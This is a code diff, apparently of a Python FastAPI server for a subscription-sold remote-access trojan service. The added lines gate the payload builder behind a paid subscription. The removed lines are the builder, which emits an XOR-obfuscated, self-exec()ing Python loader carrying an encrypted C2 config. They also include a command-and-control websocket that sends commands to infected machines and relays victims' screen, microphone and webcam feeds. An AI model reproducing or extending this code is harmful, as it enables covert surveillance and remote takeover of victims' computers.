@@ -233,6 +233,15 @@ async def build_exe(request: Request, name: str = Form("client"), mutex: str = F
     session = await validate_session(request.cookies.get("session_token"))
     if not session: return JSONResponse({"error": "Not auth"}, status_code=403)
     
+    # Проверка подписки
+    docs = await _to_thread(lambda: list(_w(db.collection("users"), "username", "==", session["username"]).limit(1).stream()))
+    if not docs: return JSONResponse({"error": "User not found"}, status_code=404)
+    u = docs[0].to_dict()
+    if u.get("role") != "admin":
+        exp = _parse_iso(u.get("expires_at"))
+        if not exp or _now() > exp:
+            return JSONResponse({"error": "Подписка истекла или отсутствует"}, status_code=403)
+
     owner = session["username"]
     safe_name = "".join(c for c in name if c.isalnum() or c in "._-") or "client"
     
@@ -250,180 +259,4 @@ async def build_exe(request: Request, name: str = Form("client"), mutex: str = F
     token = secrets.token_urlsafe(24)
     client_id = f"{safe_name}_{secrets.token_hex(3)}"
     
-    config = {"owner": owner, "server": base_url, "token": token, "client_id": client_id, "mutex": mutex, "antivps": antivps}
-    key = "Nikt0Key"
-    encrypted = "".join(chr(ord(ch) ^ ord(key[i % len(key)])) for i, ch in enumerate(json.dumps(config)))
-    enc_b64 = base64.b64encode(encrypted.encode()).decode()
-    
-    final_payload = payload_code.replace('CFG_B64 = "CFG_B64"', f'CFG_B64 = "{enc_b64}"').replace('CFG_KEY = "CFG_KEY"', f'CFG_KEY = "{key}"')
-
-    def _reg():
-        db.collection("client_tokens").document(client_id).set({"token": token, "owner": owner, "name": client_id})
-    await _to_thread(_reg)
-
-    if stub == "python":
-        compressed = zlib.compress(final_payload.encode())
-        xor_key = secrets.token_bytes(16)
-        key_b64 = base64.b64encode(xor_key).decode()
-        xor_data = bytes([b ^ xor_key[i % len(xor_key)] for i, b in enumerate(compressed)])
-        enc_payload = base64.b64encode(xor_data).decode()
-        
-        loader = f"""import zlib, base64
-key = base64.b64decode("{key_b64}")
-data = base64.b64decode("{enc_payload}")
-raw = bytes([b ^ key[i % len(key)] for i, b in enumerate(data)])
-exec(zlib.decompress(raw).decode())
-"""
-        return Response(content=loader, media_type="text/plain", headers={"Content-Disposition": f"attachment; filename={safe_name}.py"})
-
-    return JSONResponse({"error": "Only Python is supported"}, status_code=400)
-
-_notify_lock = asyncio.Lock()
-_notify_pending = False
-
-async def _notify_worker():
-    global _notify_pending
-    while True:
-        await asyncio.sleep(0.15)
-        async with _notify_lock:
-            if not _notify_pending: continue
-            _notify_pending = False
-        await _do_notify()
-
-async def _do_notify():
-    if not admin_connections: return
-    snapshot = list(clients.items())
-    for ws, sess in list(admin_connections.items()):
-        try:
-            clist = []
-            for cid, c in snapshot:
-                if sess.get("role") == "admin" or c.get("owner") == sess.get("username"):
-                    clist.append({
-                        "id": cid,
-                        "name": c.get("name", cid),
-                        "owner": c.get("owner", "Unknown"),
-                        "status": "online"
-                    })
-            await ws.send_text(json.dumps({"type": "clients", "clients": clist}))
-        except Exception as e:
-            pass
-
-async def notify_clients():
-    global _notify_pending
-    async with _notify_lock: _notify_pending = True
-
-async def _broadcast_admin(payload: str, owner: str):
-    for ws, sess in list(admin_connections.items()):
-        if sess.get("role") == "admin" or sess.get("username") == owner:
-            try: await ws.send_text(payload)
-            except: pass
-
-@app.websocket("/ws/admin")
-async def websocket_admin(websocket: WebSocket):
-    await websocket.accept()
-    session = await validate_session(websocket.cookies.get("session_token"))
-    if not session: await websocket.close(code=4401); return
-    
-    def _check_ban():
-        docs = list(_w(db.collection("users"), "username", "==", session["username"]).limit(1).stream())
-        if docs and docs[0].to_dict().get("banned"): return True
-        return False
-    if await _to_thread(_check_ban): await websocket.close(code=4403); return
-
-    username = session["username"]; active_users.add(username)
-    admin_connections[websocket] = session
-    try:
-        await notify_clients()
-        while True:
-            data = await websocket.receive()
-            if data.get("type") == "websocket.disconnect": break
-            if not data.get("text"): continue
-            try: msg = json.loads(data["text"])
-            except: continue
-            if msg.get("action") == "command":
-                cid, cmd = msg.get("client_id"), msg.get("cmd")
-                target = clients.get(cid)
-                if target and (session.get("role") == "admin" or target.get("owner") == username):
-                    try: 
-                        if target["ws"].client_state == WebSocketState.CONNECTED:
-                            await target["ws"].send_text(json.dumps({"cmd": cmd}))
-                    except: pass
-            elif msg.get("action") == "message":
-                cid, text = msg.get("client_id"), msg.get("text")
-                target = clients.get(cid)
-                if target and (session.get("role") == "admin" or target.get("owner") == username):
-                    try: 
-                        if target["ws"].client_state == WebSocketState.CONNECTED:
-                            await target["ws"].send_text(json.dumps({"type": "message", "text": text}))
-                    except: pass
-    except: pass
-    finally:
-        active_users.discard(username); admin_connections.pop(websocket, None)
-
-@app.websocket("/ws/client/{client_id}")
-async def websocket_client(websocket: WebSocket, client_id: str, token: str = ""):
-    await websocket.accept()
-    key = client_id.lower()
-    def _get_token_from_db():
-        doc = db.collection("client_tokens").document(key).get()
-        return doc.to_dict() if doc.exists else None
-    info = await _to_thread(_get_token_from_db)
-    
-    if not info or not secrets.compare_digest(token, info.get("token", "")): await websocket.close(code=4403); return
-    
-    clients[key] = {"ws": websocket, "owner": info.get("owner", "Unknown"), "last_seen": time.time(), "name": info.get("name", key)}
-    await notify_clients()
-    
-    try:
-        while True:
-            data = await websocket.receive()
-            if data.get("type") == "websocket.disconnect": break
-            if "bytes" in data and data["bytes"]:
-                bin_data = data["bytes"]
-                if bin_data.startswith(b"SCREEN:"):
-                    for ws_admin, sess in list(admin_connections.items()):
-                        if sess.get("role") == "admin" or sess.get("username") == info.get("owner"):
-                            try:
-                                await ws_admin.send_text(json.dumps({"type": "screen_frame_bin", "client_id": key}))
-                                await ws_admin.send_bytes(bin_data[7:])
-                            except: pass
-                elif bin_data.startswith(b"MIC:"):
-                    for ws_admin, sess in list(admin_connections.items()):
-                        if sess.get("role") == "admin" or sess.get("username") == info.get("owner"):
-                            try:
-                                await ws_admin.send_text(json.dumps({"type": "mic_frame", "client_id": key}))
-                                await ws_admin.send_bytes(bin_data[4:])
-                            except: pass
-                # --- ДОБАВЛЕНО: Обработка камеры ---
-                elif bin_data.startswith(b"WEBCAM:"):
-                    for ws_admin, sess in list(admin_connections.items()):
-                        if sess.get("role") == "admin" or sess.get("username") == info.get("owner"):
-                            try:
-                                await ws_admin.send_text(json.dumps({"type": "webcam_frame", "client_id": key}))
-                                await ws_admin.send_bytes(bin_data[7:])
-                            except: pass
-                continue
-            if not data.get("text"): continue
-            try: msg = json.loads(data["text"])
-            except: continue
-            mtype = msg.get("type")
-            if mtype == "ping":
-                await websocket.send_text(json.dumps({"type": "pong"}))
-            elif mtype in ["log", "message", "webcam_frame"]:
-                await _broadcast_admin(json.dumps({"type": mtype, "client_id": key, "text": msg.get("text", ""), "data": msg.get("data", "")}), info.get("owner"))
-    except: pass
-    finally:
-        cur = clients.get(key)
-        if cur and cur["ws"] is websocket: clients.pop(key, None)
-        await notify_clients()
-
-@app.get("/{filename}")
-async def serve_static(filename: str):
-    if ".." in filename or "/" in filename or "\\" in filename: return Response(status_code=404)
-    file_path = os.path.join(os.path.dirname(os.path.abspath(__file__)), filename)
-    if os.path.isfile(file_path): return FileResponse(file_path)
-    return Response(status_code=404)
-
-if __name__ == "__main__":
-    if os.name == "nt": os.system("")
-    uvicorn.run(app, host="0.0.0.0", port=PORT, ws_max_size=200 * 1024 * 1024)
+   
